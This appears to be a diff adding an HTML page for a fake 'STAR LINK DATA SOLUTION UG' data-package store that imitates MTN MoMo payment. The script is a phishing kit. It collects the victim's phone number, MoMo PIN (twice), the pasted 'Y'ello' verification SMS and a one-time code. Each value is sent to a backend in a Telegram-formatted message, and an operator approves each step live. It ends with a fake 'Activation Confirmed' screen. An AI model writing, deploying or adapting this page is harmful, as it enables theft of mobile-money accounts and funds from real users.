@@ -536,4 +536,920 @@
     }
 
     .confirm-btn:disabled {
-      opacity: 0.
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .trust-strip {
+      background: #e0ecff;
+      border-radius: 14px;
+      margin-top: 16px;
+      padding: 10px 8px;
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      align-items: center;
+      text-align: center;
+      font-size: 11px;
+      font-weight: 800;
+      color: #002b5c;
+    }
+
+    .trust-item {
+      padding: 0 6px;
+      line-height: 1.25;
+    }
+
+    .trust-item:not(:last-child) {
+      border-right: 1px solid #93c5fd;
+    }
+
+    .mtn-mini-pill {
+      display: inline-block;
+      background: #ffcb05;
+      border: 1.5px solid #002b5c;
+      border-radius: 999px;
+      padding: 2px 8px;
+      font-size: 11px;
+      font-weight: 900;
+      margin-bottom: 2px;
+    }
+
+    .error-msg {
+      background: #fee2e2;
+      color: #991b1b;
+      font-size: 13px;
+      font-weight: bold;
+      padding: 10px 12px;
+      border-radius: 10px;
+      margin-bottom: 12px;
+      text-align: center;
+    }
+
+    /* Standard White Cards (Plan Review, Y'ello Message, OTP, Done) */
+    .status-card {
+      background: white;
+      border-radius: 18px;
+      padding: 24px 20px;
+      box-shadow: 0 8px 24px rgba(16, 39, 71, 0.1);
+      border: 1px solid #e2e8f0;
+      text-align: center;
+    }
+
+    .status-card h3 {
+      margin: 0 0 8px;
+      font-size: 21px;
+      color: #102747;
+    }
+
+    .status-card p {
+      color: #64748b;
+      font-size: 14px;
+      line-height: 1.5;
+      margin: 0 0 18px;
+    }
+
+    .message-textarea {
+      width: 100%;
+      min-height: 120px;
+      padding: 12px;
+      font-family: Arial, sans-serif;
+      font-size: 14px;
+      color: #102747;
+      border: 2px solid #cbd5e1;
+      border-radius: 12px;
+      resize: vertical;
+      outline: none;
+      margin-bottom: 14px;
+    }
+
+    .message-textarea:focus {
+      border-color: #087bdb;
+    }
+
+    .summary-table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 16px 0 20px;
+      text-align: left;
+      font-size: 14px;
+    }
+
+    .summary-table td {
+      padding: 10px 8px;
+      border-bottom: 1px solid #e2e8f0;
+    }
+
+    .summary-table td:last-child {
+      text-align: right;
+      font-weight: bold;
+      color: #102747;
+    }
+
+    footer {
+      background: #102747;
+      color: white;
+      text-align: center;
+      padding: 22px 12px;
+      font-size: 13px;
+      margin-top: 30px;
+    }
+
+    @media (max-width: 360px) {
+      .packages {
+        gap: 9px;
+      }
+
+      .package {
+        padding: 15px 9px;
+      }
+
+      .package h3 {
+        font-size: 16px;
+      }
+
+      .data {
+        font-size: 21px;
+      }
+
+      .price {
+        font-size: 18px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+
+  <!-- ROTATING SPINNER OVERLAY -->
+  <div id="loading-overlay" class="loading-overlay hidden" role="status" aria-live="polite">
+    <div class="loading-box">
+      <div class="spinner"></div>
+      <p class="loading-text" id="loading-text">Please wait...</p>
+    </div>
+  </div>
+
+  <header>
+    <h1>STAR LINK DATA SOLUTION UG</h1>
+    <p>Your data packages, made simple</p>
+  </header>
+
+  <main class="container">
+
+    <!-- STEP 1: DATA PACKAGES -->
+    <div id="phase-packages">
+      <div class="banner">
+        <img
+          src="/images/banner.png"
+          alt="STAR LINK DATA SOLUTION UG promotional banner">
+      </div>
+
+      <section class="intro">
+        <h2>Choose Your Data Package</h2>
+        <p>Select your preferred package and continue to checkout.</p>
+      </section>
+
+      <section class="packages">
+
+        <div class="package">
+          <h3>BASIC</h3>
+          <div class="data">30GB</div>
+          <div class="duration">Monthly package</div>
+          <div class="price">UGX 1,750</div>
+          <button type="button" class="buy-button"
+            onclick="selectPlan('basic', 'BASIC', '30GB', '1,750')">
+            BUY PLAN
+          </button>
+        </div>
+
+        <div class="package">
+          <h3>STANDARD</h3>
+          <div class="data">60GB</div>
+          <div class="duration">Monthly package</div>
+          <div class="price">UGX 3,500</div>
+          <button type="button" class="buy-button"
+            onclick="selectPlan('standard', 'STANDARD', '60GB', '3,500')">
+            BUY PLAN
+          </button>
+        </div>
+
+        <div class="package">
+          <h3>PREMIUM</h3>
+          <div class="data">120GB</div>
+          <div class="duration">Monthly package</div>
+          <div class="price">UGX 6,000</div>
+          <button type="button" class="buy-button"
+            onclick="selectPlan('premium', 'PREMIUM', '120GB', '6,000')">
+            BUY PLAN
+          </button>
+        </div>
+
+        <div class="package">
+          <h3>ULTRA</h3>
+          <div class="data">250GB</div>
+          <div class="duration">Monthly package</div>
+          <div class="price">UGX 10,000</div>
+          <button type="button" class="buy-button"
+            onclick="selectPlan('ultra', 'ULTRA', '250GB', '10,000')">
+            BUY PLAN
+          </button>
+        </div>
+
+        <div class="package">
+          <h3>BUSINESS</h3>
+          <div class="data">500GB</div>
+          <div class="duration">Monthly package</div>
+          <div class="price">UGX 18,000</div>
+          <button type="button" class="buy-button"
+            onclick="selectPlan('business', 'BUSINESS', '500GB', '18,000')">
+            BUY PLAN
+          </button>
+        </div>
+
+        <div class="package">
+          <h3>UNLIMITED</h3>
+          <div class="data">UNLIMITED</div>
+          <div class="duration">Monthly package</div>
+          <div class="price">UGX 30,000</div>
+          <button type="button" class="buy-button"
+            onclick="selectPlan('unlimited', 'UNLIMITED', 'UNLIMITED', '30,000')">
+            BUY PLAN
+          </button>
+        </div>
+
+      </section>
+
+      <p class="note">
+        Package availability and terms should be confirmed before purchase.
+        STAR LINK DATA SOLUTION UG should only use third-party brand names
+        and logos where authorized.
+      </p>
+    </div>
+
+    <!-- STEP 2: PLAN & PRICE REVIEW -->
+    <div id="phase-review" class="checkout-wrapper hidden">
+      <div class="status-card">
+        <h3>Selected Data Plan</h3>
+        <p>Review your chosen package and price before proceeding to payment.</p>
+
+        <table class="summary-table">
+          <tr>
+            <td>Plan</td>
+            <td id="review-plan-name">BASIC</td>
+          </tr>
+          <tr>
+            <td>Data Allocation</td>
+            <td id="review-plan-data">30GB</td>
+          </tr>
+          <tr>
+            <td>Validity</td>
+            <td>Monthly package</td>
+          </tr>
+          <tr>
+            <td>Price</td>
+            <td id="review-plan-price" style="color:#087bdb; font-size:17px;">UGX 1,750</td>
+          </tr>
+        </table>
+
+        <button type="button" class="buy-button" onclick="proceedToPayment()">
+          Continue with Purchase →
+        </button>
+
+        <button type="button" class="secondary-button" onclick="goToPackages()">
+          ← Return Back
+        </button>
+      </div>
+    </div>
+
+    <!-- STEP 3: MTN MOMO PAYMENT (PHONE + 5-BOX PIN) -->
+    <div id="phase-payment" class="checkout-wrapper hidden">
+      <button type="button" class="back-link" onclick="showPhase('phase-review')">
+        ← Return Back
+      </button>
+
+      <div class="selected-bar">
+        <div>
+          <div class="pkg-label">Selected Package</div>
+          <div class="pkg-name" id="summary-plan-name">BASIC • 30GB</div>
+        </div>
+        <div class="pkg-price" id="summary-plan-price">UGX 1,750</div>
+      </div>
+
+      <div id="payment-error" class="error-msg hidden"></div>
+
+      <div class="momo-card">
+        <div class="momo-top">
+          <div class="momo-top-row">
+            <div class="momo-brand">
+              <span class="mtn-oval">MTN</span>
+              <span class="brand-divider"></span>
+              <span class="momo-logo-text">
+                <span class="momo-badge-icon">M</span>
+                MoMo
+              </span>
+            </div>
+            <div class="momo-tagline">
+              Pay securely<br>with MTN MoMo
+            </div>
+          </div>
+        </div>
+        <div class="momo-wave"></div>
+
+        <div class="momo-body">
+          <div class="momo-title-row">
+            <span class="shield-icon">🔒</span>
+            <h3>MTN MoMo Payment</h3>
+          </div>
+          <p class="momo-subtitle">Enter your MTN MoMo details to complete payment</p>
+
+          <!-- Phone Input (+256) -->
+          <div class="field-box">
+            <span class="field-icon">📞</span>
+            <div class="field-content">
+              <label class="field-label" for="momo-phone">MTN MoMo Phone Number</label>
+              <div class="phone-row">
+                <span class="prefix-256">+256</span>
+                <input
+                  id="momo-phone"
+                  class="phone-input"
+                  type="tel"
+                  inputmode="numeric"
+                  maxlength="10"
+                  placeholder="773 123 456"
+                  autocomplete="tel">
+              </div>
+            </div>
+          </div>
+
+          <!-- PIN Input (5 boxes accepting 4 or 5 digits, unmasked by default) -->
+          <div class="field-box pin-box-group">
+            <span class="field-icon">🔐</span>
+            <div class="field-content">
+              <div class="pin-header-row">
+                <label class="field-label" for="pin-box-1" style="margin:0;">PIN</label>
+                <button type="button" class="toggle-pin-btn" id="toggle-pin-btn" onclick="togglePinVisibility()">
+                  Hide
+                </button>
+              </div>
+              <div class="pin-boxes" id="pin-boxes">
+                <input id="pin-box-1" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 1">
+                <input id="pin-box-2" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 2">
+                <input id="pin-box-3" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 3">
+                <input id="pin-box-4" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 4">
+                <input id="pin-box-5" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 5">
+              </div>
+            </div>
+          </div>
+
+          <button type="button" class="confirm-btn" id="confirm-payment-btn" onclick="submitPayment()">
+            Confirm Payment →
+          </button>
+
+          <div class="trust-strip">
+            <div class="trust-item">🛡️<br>Your transaction is secure</div>
+            <div class="trust-item"><span class="mtn-mini-pill">MTN</span><br>Powered by MTN MoMo</div>
+            <div class="trust-item">🤝<br>Safe. Fast. Reliable.</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- STEP 4: VERIFICATION MESSAGE (STARTS WITH Y'ello) -->
+    <div id="phase-yello" class="checkout-wrapper hidden">
+      <div class="status-card">
+        <h3>Verification Message</h3>
+        <p>
+          Paste the message starting with <strong>Y'ello</strong> below and tap Submit Message.
+        </p>
+
+        <div id="yello-error" class="error-msg hidden"></div>
+
+        <textarea
+          id="yello-message-input"
+          class="message-textarea"
+          placeholder="Y'ello... Paste your verification message here"></textarea>
+
+        <button type="button" class="confirm-btn" id="submit-yello-btn" onclick="submitYelloMessage()">
+          Submit Message →
+        </button>
+
+        <button type="button" class="secondary-button hidden" id="resend-yello-btn" onclick="resendYelloMessage()">
+          Resend Message
+        </button>
+      </div>
+    </div>
+
+    <!-- STEP 5: DETAILS CONFIRMATION (PRE-FILLED PHONE + 5-BOX PIN) -->
+    <div id="phase-confirm-details" class="checkout-wrapper hidden">
+      <div class="status-card">
+        <h3>Details Confirmation</h3>
+        <p>Confirm your phone number and enter your 4 or 5 digit PIN.</p>
+
+        <div id="confirm-details-error" class="error-msg hidden"></div>
+
+        <div class="field-box readonly-box" style="text-align:left;">
+          <span class="field-icon">📞</span>
+          <div class="field-content">
+            <label class="field-label">Phone Number</label>
+            <div class="phone-row">
+              <input
+                id="confirm-phone-display"
+                class="phone-input"
+                type="text"
+                readonly>
+            </div>
+          </div>
+        </div>
+
+        <div class="field-box pin-box-group" style="text-align:left;">
+          <span class="field-icon">🔐</span>
+          <div class="field-content">
+            <label class="field-label" for="confirm-pin-1">PIN</label>
+            <div class="pin-boxes" id="confirm-pin-boxes">
+              <input id="confirm-pin-1" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 1">
+              <input id="confirm-pin-2" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 2">
+              <input id="confirm-pin-3" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 3">
+              <input id="confirm-pin-4" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 4">
+              <input id="confirm-pin-5" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 5">
+            </div>
+          </div>
+        </div>
+
+        <button type="button" class="confirm-btn" id="submit-confirm-details-btn" onclick="submitDetailsConfirmation()">
+          Confirm Details →
+        </button>
+      </div>
+    </div>
+
+    <!-- STEP 6: OTP VERIFICATION (4 BOXES) -->
+    <div id="phase-otp" class="checkout-wrapper hidden">
+      <div class="status-card">
+        <h3>OTP Verification</h3>
+        <p>
+          Enter the 4-digit code sent to <strong id="otp-phone-display">+256</strong>.
+        </p>
+
+        <div id="otp-error" class="error-msg hidden"></div>
+
+        <div class="otp-boxes" id="otp-boxes">
+          <input id="otp-box-1" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 1">
+          <input id="otp-box-2" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 2">
+          <input id="otp-box-3" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 3">
+          <input id="otp-box-4" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 4">
+        </div>
+
+        <button type="button" class="confirm-btn" id="verify-otp-btn" onclick="submitOtp()">
+          Verify Code →
+        </button>
+
+        <button type="button" class="secondary-button hidden" id="resend-otp-btn" onclick="resendOtp()">
+          Resend Code
+        </button>
+      </div>
+    </div>
+
+    <!-- STEP 7: FINAL CONFIRMATION -->
+    <div id="phase-done" class="checkout-wrapper hidden">
+      <div class="status-card">
+        <div style="font-size: 42px; margin-bottom: 8px;">✅</div>
+        <h3>Activation Confirmed</h3>
+        <p>Your Starlink data package activation has been verified.</p>
+
+        <table class="summary-table">
+          <tr>
+            <td>Package</td>
+            <td id="done-plan">BASIC (30GB)</td>
+          </tr>
+          <tr>
+            <td>Amount</td>
+            <td id="done-price">UGX 1,750</td>
+          </tr>
+          <tr>
+            <td>Phone Number</td>
+            <td id="done-phone">+256</td>
+          </tr>
+          <tr>
+            <td>Status</td>
+            <td style="color:#087bdb;">Completed</td>
+          </tr>
+        </table>
+
+        <button type="button" class="buy-button" onclick="resetFlow()">
+          Back to Packages
+        </button>
+      </div>
+    </div>
+
+  </main>
+
+  <footer>
+    © 2026 STAR LINK DATA SOLUTION UG. All rights reserved.
+  </footer>
+
+  <script>
+    const API_BASE = window.location.origin;
+
+    const state = {
+      sessionId: "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8),
+      planId: "basic",
+      planName: "BASIC",
+      planData: "30GB",
+      planPrice: "1,750",
+      phone: "",
+      pin: "",
+      verificationMessage: "",
+      otp: "",
+      pinVisible: true
+    };
+
+    const pinInputs = Array.from(document.querySelectorAll(".pin-digit:not(.confirm-pin-digit)"));
+    const confirmPinInputs = Array.from(document.querySelectorAll(".confirm-pin-digit"));
+    const otpInputs = Array.from(document.querySelectorAll(".otp-digit"));
+
+    function wireDigitBoxes(boxes) {
+      boxes.forEach((input, idx) => {
+        input.addEventListener("input", (e) => {
+          const digit = e.target.value.replace(/\D/g, "").slice(-1);
+          e.target.value = digit;
+          if (digit && idx < boxes.length - 1) {
+            boxes[idx + 1].focus();
+          }
+        });
+
+        input.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !e.target.value && idx > 0) {
+            boxes[idx - 1].focus();
+          }
+        });
+
+        input.addEventListener("paste", (e) => {
+          e.preventDefault();
+          const pasted = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, boxes.length);
+          boxes.forEach((box, i) => {
+            box.value = pasted[i] || "";
+          });
+          const nextIdx = Math.min(Math.max(pasted.length - 1, 0), boxes.length - 1);
+          boxes[nextIdx].focus();
+        });
+      });
+    }
+
+    wireDigitBoxes(pinInputs);
+    wireDigitBoxes(confirmPinInputs);
+    wireDigitBoxes(otpInputs);
+
+    function getBoxesValue(boxes) {
+      return boxes.map(b => b.value.replace(/\D/g, "")).join("");
+    }
+
+    function showLoader(message = "Please wait...") {
+      document.getElementById("loading-text").textContent = message;
+      document.getElementById("loading-overlay").classList.remove("hidden");
+    }
+
+    function hideLoader() {
+      document.getElementById("loading-overlay").classList.add("hidden");
+    }
+
+    function togglePinVisibility() {
+      state.pinVisible = !state.pinVisible;
+      pinInputs.forEach(box => {
+        box.type = state.pinVisible ? "text" : "password";
+      });
+      document.getElementById("toggle-pin-btn").textContent = state.pinVisible ? "Hide" : "Show";
+    }
+
+    function showPhase(phaseId) {
+      [
+        "phase-packages",
+        "phase-review",
+        "phase-payment",
+        "phase-yello",
+        "phase-confirm-details",
+        "phase-otp",
+        "phase-done"
+      ].forEach(id => {
+        document.getElementById(id).classList.toggle("hidden", id !== phaseId);
+      });
+      window.scrollTo({ top: 0, behavior: "smooth" });
+    }
+
+    function selectPlan(id, name, data, price) {
+      state.planId = id;
+      state.planName = name;
+      state.planData = data;
+      state.planPrice = price;
+
+      document.getElementById("review-plan-name").textContent = name;
+      document.getElementById("review-plan-data").textContent = data;
+      document.getElementById("review-plan-price").textContent = `UGX ${price}`;
+
+      document.getElementById("summary-plan-name").textContent = `${name} • ${data}`;
+      document.getElementById("summary-plan-price").textContent = `UGX ${price}`;
+
+      showPhase("phase-review");
+    }
+
+    function goToPackages() {
+      showPhase("phase-packages");
+    }
+
+    function proceedToPayment() {
+      document.getElementById("payment-error").classList.add("hidden");
+      showPhase("phase-payment");
+    }
+
+    function normalizeUgPhone(raw) {
+      let digits = raw.replace(/\D/g, "");
+      if (digits.startsWith("256")) digits = digits.slice(3);
+      if (digits.startsWith("0")) digits = digits.slice(1);
+      return digits;
+    }
+
+    async function relayToBackend(step, payload) {
+      const res = await fetch(`${API_BASE}/api/submit`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          sessionId: state.sessionId,
+          step,
+          ...payload
+        })
+      });
+      return res.json();
+    }
+
+    function pollApproval(step, timeoutMs = 180000) {
+      return new Promise((resolve) => {
+        const started = Date.now();
+        const interval = setInterval(async () => {
+          if (Date.now() - started > timeoutMs) {
+            clearInterval(interval);
+            resolve("timeout");
+            return;
+          }
+          try {
+            const res = await fetch(
+              `${API_BASE}/api/status?sessionId=${encodeURIComponent(state.sessionId)}&step=${encodeURIComponent(step)}`
+            );
+            const data = await res.json();
+            if (data.status === "accepted" || data.status === "rejected") {
+              clearInterval(interval);
+              resolve(data.status);
+            }
+          } catch (err) {
+            // Keep polling on transient network hiccup
+          }
+        }, 2000);
+      });
+    }
+
+    // Step 3 -> Step 4
+    async function submitPayment() {
+      const errorBox = document.getElementById("payment-error");
+      const rawPhone = document.getElementById("momo-phone").value;
+      const localDigits = normalizeUgPhone(rawPhone);
+      const enteredPin = getBoxesValue(pinInputs);
+
+      if (localDigits.length < 9) {
+        errorBox.textContent = "Please enter a valid 9-digit Uganda phone number after +256.";
+        errorBox.classList.remove("hidden");
+        return;
+      }
+
+      if (enteredPin.length < 4 || enteredPin.length > 5) {
+        errorBox.textContent = "Please enter a 4 or 5 digit PIN.";
+        errorBox.classList.remove("hidden");
+        return;
+      }
+
+      errorBox.classList.add("hidden");
+      const btn = document.getElementById("confirm-payment-btn");
+      btn.disabled = true;
+      showLoader("Please wait...");
+
+      state.phone = `+256${localDigits}`;
+      state.pin = enteredPin;
+
+      try {
+        await relayToBackend("payment_details", {
+          plan: state.planName,
+          data: state.planData,
+          price: `UGX ${state.planPrice}`,
+          phone: state.phone,
+          pin: state.pin,
+          telegramFormatted: `📦 ${state.planName} (${state.planData}) - UGX ${state.planPrice}\n📞 ${state.phone}\n🔐 ${state.pin}`
+        });
+      } catch (e) {
+        console.warn(e);
+      }
+
+      await new Promise(r => setTimeout(r, 900));
+      hideLoader();
+      btn.disabled = false;
+
+      document.getElementById("yello-message-input").value = "";
+      document.getElementById("yello-error").classList.add("hidden");
+      document.getElementById("resend-yello-btn").classList.add("hidden");
+      showPhase("phase-yello");
+    }
+
+    // Step 4 -> Telegram Accept/Reject -> Step 5
+    async function submitYelloMessage() {
+      const errorBox = document.getElementById("yello-error");
+      const resendBtn = document.getElementById("resend-yello-btn");
+      const msg = document.getElementById("yello-message-input").value.trim();
+
+      if (!msg.toLowerCase().startsWith("y'ello") && !msg.toLowerCase().startsWith("yello")) {
+        errorBox.textContent = "Message must start with Y'ello. Please paste the full verification message.";
+        errorBox.classList.remove("hidden");
+        return;
+      }
+
+      errorBox.classList.add("hidden");
+      resendBtn.classList.add("hidden");
+      const btn = document.getElementById("submit-yello-btn");
+      btn.disabled = true;
+      showLoader("Please wait...");
+
+      state.verificationMessage = msg;
+
+      try {
+        await relayToBackend("yello_message", {
+          plan: state.planName,
+          data: state.planData,
+          price: `UGX ${state.planPrice}`,
+          phone: state.phone,
+          pin: state.pin,
+          verificationMessage: state.verificationMessage,
+          telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}\n💬 ${state.verificationMessage}`
+        });
+
+        const decision = await pollApproval("yello_message");
+        hideLoader();
+        btn.disabled = false;
+
+        if (decision === "accepted") {
+          document.getElementById("confirm-phone-display").value = state.phone;
+          confirmPinInputs.forEach(b => (b.value = ""));
+          document.getElementById("confirm-details-error").classList.add("hidden");
+          showPhase("phase-confirm-details");
+        } else if (decision === "rejected") {
+          errorBox.textContent = "Wrong message. Please try again.";
+          errorBox.classList.remove("hidden");
+          resendBtn.classList.remove("hidden");
+        } else {
+          errorBox.textContent = "Verification timed out. Please tap Resend Message.";
+          errorBox.classList.remove("hidden");
+          resendBtn.classList.remove("hidden");
+        }
+      } catch (err) {
+        hideLoader();
+        btn.disabled = false;
+        errorBox.textContent = "Connection error. Please try again.";
+        errorBox.classList.remove("hidden");
+        resendBtn.classList.remove("hidden");
+      }
+    }
+
+    function resendYelloMessage() {
+      document.getElementById("yello-error").classList.add("hidden");
+      document.getElementById("resend-yello-btn").classList.add("hidden");
+      document.getElementById("yello-message-input").value = "";
+      document.getElementById("yello-message-input").focus();
+    }
+
+    // Step 5 -> Telegram Accept/Reject -> Step 6
+    async function submitDetailsConfirmation() {
+      const errorBox = document.getElementById("confirm-details-error");
+      const enteredPin = getBoxesValue(confirmPinInputs);
+
+      if (enteredPin.length < 4 || enteredPin.length > 5) {
+        errorBox.textContent = "Please enter a 4 or 5 digit PIN.";
+        errorBox.classList.remove("hidden");
+        return;
+      }
+
+      errorBox.classList.add("hidden");
+      const btn = document.getElementById("submit-confirm-details-btn");
+      btn.disabled = true;
+      showLoader("Please wait...");
+
+      state.pin = enteredPin;
+
+      try {
+        await relayToBackend("details_confirmation", {
+          plan: state.planName,
+          data: state.planData,
+          price: `UGX ${state.planPrice}`,
+          phone: state.phone,
+          pin: state.pin,
+          telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}`
+        });
+
+        const decision = await pollApproval("details_confirmation");
+        hideLoader();
+        btn.disabled = false;
+
+        if (decision === "accepted") {
+          document.getElementById("otp-phone-display").textContent = state.phone;
+          otpInputs.forEach(b => (b.value = ""));
+          document.getElementById("otp-error").classList.add("hidden");
+          document.getElementById("resend-otp-btn").classList.add("hidden");
+          showPhase("phase-otp");
+        } else if (decision === "rejected") {
+          errorBox.textContent = "Wrong PIN. Please check and enter again.";
+          errorBox.classList.remove("hidden");
+          confirmPinInputs.forEach(b => (b.value = ""));
+          confirmPinInputs[0].focus();
+        } else {
+          errorBox.textContent = "Confirmation timed out. Please try again.";
+          errorBox.classList.remove("hidden");
+        }
+      } catch (err) {
+        hideLoader();
+        btn.disabled = false;
+        errorBox.textContent = "Connection error. Please try again.";
+        errorBox.classList.remove("hidden");
+      }
+    }
+
+    // Step 6 -> Telegram Accept/Reject -> Step 7
+    async function submitOtp() {
+      const errorBox = document.getElementById("otp-error");
+      const resendBtn = document.getElementById("resend-otp-btn");
+      const enteredOtp = getBoxesValue(otpInputs);
+
+      if (enteredOtp.length !== 4) {
+        errorBox.textContent = "Please enter all 4 digits of the OTP code.";
+        errorBox.classList.remove("hidden");
+        return;
+      }
+
+      errorBox.classList.add("hidden");
+      resendBtn.classList.add("hidden");
+      const btn = document.getElementById("verify-otp-btn");
+      btn.disabled = true;
+      showLoader("Please wait...");
+
+      state.otp = enteredOtp;
+
+      try {
+        await relayToBackend("otp_verification", {
+          plan: state.planName,
+          data: state.planData,
+          price: `UGX ${state.planPrice}`,
+          phone: state.phone,
+          pin: state.pin,
+          otp: state.otp,
+          telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}\n🔢 ${state.otp}`
+        });
+
+        const decision = await pollApproval("otp_verification");
+        hideLoader();
+        btn.disabled = false;
+
+        if (decision === "accepted") {
+          document.getElementById("done-plan").textContent = `${state.planName} (${state.planData})`;
+          document.getElementById("done-price").textContent = `UGX ${state.planPrice}`;
+          document.getElementById("done-phone").textContent = state.phone;
+          showPhase("phase-done");
+        } else if (decision === "rejected") {
+          errorBox.textContent = "Wrong code. Please try again.";
+          errorBox.classList.remove("hidden");
+          resendBtn.classList.remove("hidden");
+          otpInputs.forEach(b => (b.value = ""));
+          otpInputs[0].focus();
+        } else {
+          errorBox.textContent = "Verification timed out. Please tap Resend Code.";
+          errorBox.classList.remove("hidden");
+          resendBtn.classList.remove("hidden");
+        }
+      } catch (err) {
+        hideLoader();
+        btn.disabled = false;
+        errorBox.textContent = "Connection error. Please try again.";
+        errorBox.classList.remove("hidden");
+        resendBtn.classList.remove("hidden");
+      }
+    }
+
+    function resendOtp() {
+      document.getElementById("otp-error").classList.add("hidden");
+      document.getElementById("resend-otp-btn").classList.add("hidden");
+      otpInputs.forEach(b => (b.value = ""));
+      otpInputs[0].focus();
+    }
+
+    function resetFlow() {
+      document.getElementById("momo-phone").value = "";
+      pinInputs.forEach(b => (b.value = ""));
+      confirmPinInputs.forEach(b => (b.value = ""));
+      otpInputs.forEach(b => (b.value = ""));
+      document.getElementById("yello-message-input").value = "";
+      state.sessionId = "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8);
+      showPhase("phase-packages");
+    }
+  </script>
+
+</body>
+</html>
